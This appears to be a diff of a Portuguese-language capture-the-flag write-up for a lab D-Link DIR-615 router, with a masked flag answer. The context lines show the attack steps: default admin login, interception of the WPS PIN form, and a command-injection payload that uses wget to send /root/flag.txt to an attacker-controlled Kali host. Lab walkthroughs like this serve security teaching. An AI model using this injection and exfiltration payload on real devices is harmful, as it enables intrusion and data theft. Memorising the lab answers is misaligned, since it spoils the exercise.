@@ -13,7 +13,7 @@ curl -I http://<IP>/
 
 A interface HTTP apresenta um D-Link DIR-615, hardware C2 e firmware 3.03WW. Autentique-se no painel com o usuário padrão `admin` e senha vazia. Em **WPS**, abra a função de conexão por PIN. Intercepte o envio com Burp Suite ou com as ferramentas de rede do navegador e envie a requisição para o Repeater. O formulário usa `POST /set_sta_enrollee_pin.cgi`; preserve os demais campos e cookies, alterando somente `set_sta_enrollee_pin`.
 
-## 2. Confirmar a injeção de comando
+## Pergunta 1 - What is the flag?
 
 Na Kali, inicie um servidor HTTP que mostre as requisições recebidas:
 
@@ -31,11 +31,7 @@ set_sta_enrollee_pin=wget+http://<KALI_IP>:8080/$(cat+/root/flag.txt)
 
 A resposta HTTP do roteador pode não mostrar a saída do comando; leia a linha `GET` recebida no servidor da Kali. Decodifique a URL se necessário e copie exatamente o valor da flag.
 
-## Perguntas e respostas mascaradas
-
-| Tarefa | # | Pergunta | Resposta mascarada |
-| --- | --- | --- | --- |
-| - | 1 | What is the flag? | `THM{EXF...}` |
+Resposta: `THM{EXF...}`
 
 ## Arquivos auxiliares
 
